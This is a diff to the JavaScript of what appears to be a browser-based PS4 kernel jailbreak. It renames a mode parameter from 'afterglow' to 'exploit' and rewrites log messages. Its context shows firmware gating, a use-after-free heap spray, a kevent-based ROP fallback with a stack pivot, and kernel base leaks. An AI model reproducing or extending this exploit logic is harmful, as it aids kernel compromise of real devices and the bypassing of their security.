@@ -137,7 +137,7 @@ const FROM_LANDING = (function () {
    visible countdown. A probe is exempt: it fires nothing and patches
    nothing. */
 const SENT_HOME = (function () {
-  const want = params.get("afterglow");
+  const want = params.get("exploit");
   if (!want || want === "probe" || FROM_LANDING) return false;
   try {
     /* Pin the page to the .fail look: the message lives in #msg, which is
@@ -520,7 +520,7 @@ let mainMf = null,
        so it is refused here, before anything is touched. */
     const SUPPORTED = ["14.04", "14.02", "14.00", "13.52", "13.50", "13.04", "13.02",
                    "13.00", "12.52", "12.50", "12.02", "12.00"];
-    if (params.get("afterglow") && SUPPORTED.indexOf(fwKey) < 0) {
+    if (params.get("exploit") && SUPPORTED.indexOf(fwKey) < 0) {
       mark("FW-UNSUPPORTED", fwKey + " -- this build has a kernel stage for "
            + SUPPORTED.join(", ") + " only");
       state("firmware " + fwKey + " is not supported", "fail");
@@ -623,7 +623,7 @@ let mainMf = null,
 
     // afterglow brings its own kernel stage, so this run does not need the
     // host's kernel table at all.
-    const OWN_KERNEL_STAGE = !!params.get("afterglow");
+    const OWN_KERNEL_STAGE = !!params.get("exploit");
     const NEED_K = OWN_KERNEL_STAGE ? [] : [
       "k_idt_rsvd",
       "k_oid_kern_file",
@@ -1044,7 +1044,7 @@ let mainMf = null,
       return;
     }
 
-    if (params.get("afterglow")) {
+    if (params.get("exploit")) {
       /* Arming requires a step from the landing page. A probe
          (afterglow=probe) fires no trigger and patches nothing, so a restored
          page may run that. */
@@ -1053,7 +1053,7 @@ let mainMf = null,
          attempts leave the browser close to its memory limit.  With
          ?kevent=1 the failed spray is skipped entirely and the kevent
          path starts with a clean heap. */
-      const KEVENT_ONLY = params.get("kevent") === "1" || params.get("afterglow") === "kevent";
+      const KEVENT_ONLY = params.get("kevent") === "1" || params.get("exploit") === "kevent";
       /* `ag` must live outside the try: the kevent fallback below uses
          the same module object (loadPayload) after afterglow returns. */
       let ag = agModule;
@@ -1071,8 +1071,8 @@ let mainMf = null,
           /* No UAF, no spray, no kernel writes.  loadPayload still needs
              afterglow's host context. */
           if (ag.setHost) ag.setHost(agCtx);
-          mark("HX", "kevent-only: skipping the dead afterglow UAF spray");
-        } else if (params.get("afterglow") === "probe") {
+          mark("HX", "kevent-only: skipping UAF spray (dead on 14.04)");
+        } else if (params.get("exploit") === "probe") {
           const probed = ag.probeAfterglow(agCtx);
           agOk = !!(probed && probed.ok);
         } else {
@@ -1091,8 +1091,8 @@ let mainMf = null,
          manipulation through PS4-specific kevent filters (0xffe9, 0xffee).
          No UAF needed — builds per-call ROP chains in shared memory,
          triggered via POPRSP stack pivot through kevent. */
-      if (!agOk && fwKey === "14.04" && params.get("afterglow") !== "probe") {
-        mark("HX", "afterglow UAF failed on 14.04, trying the kevent path");
+      if (!agOk && fwKey === "14.04" && params.get("exploit") !== "probe") {
+        mark("HX", "UAF failed on 14.04, trying the kevent path");
 
         /* The old block below derived kbase by probing kread8 at guessed
            bases, which needs the very ROP primitive it is trying to
@@ -1126,12 +1126,12 @@ let mainMf = null,
           /* Check if afterglow managed to get a base despite overall failure */
           if (state.afterglow && state.afterglow.base) {
             seedKbase = state.afterglow.base;
-            mark("HX", "using kernel base from afterglow leak: " + seedKbase);
+            mark("HX", "using kernel base from prior leak: " + seedKbase);
           }
 
           if (!seedKbase && ag && ag._STATE && ag._STATE.base) {
             seedKbase = ag._STATE.base;
-            mark("HX", "using kernel base from afterglow STATE: " + seedKbase);
+            mark("HX", "using kernel base from STATE: " + seedKbase);
           }
 
           /* Sysctl kernel address leak: try two methods.
@@ -1760,7 +1760,7 @@ let mainMf = null,
       // afterwards -- afterglow IS the kernel stage, not a prelude to one.
       return;
     }
-    mark("JB-END", "afterglow is the kernel stage -- without afterglow= nothing runs here");
+    mark("JB-END", "no exploit mode set -- nothing to run (use ?exploit=run)");
     try { if (mainArmed && mainMf && mainOrig && p) { p.write8(mainMf, mainOrig); mainArmed = false; } } catch (e) {}
     try { finishUI(false); } catch (e) {}
   } catch (eOuter) {
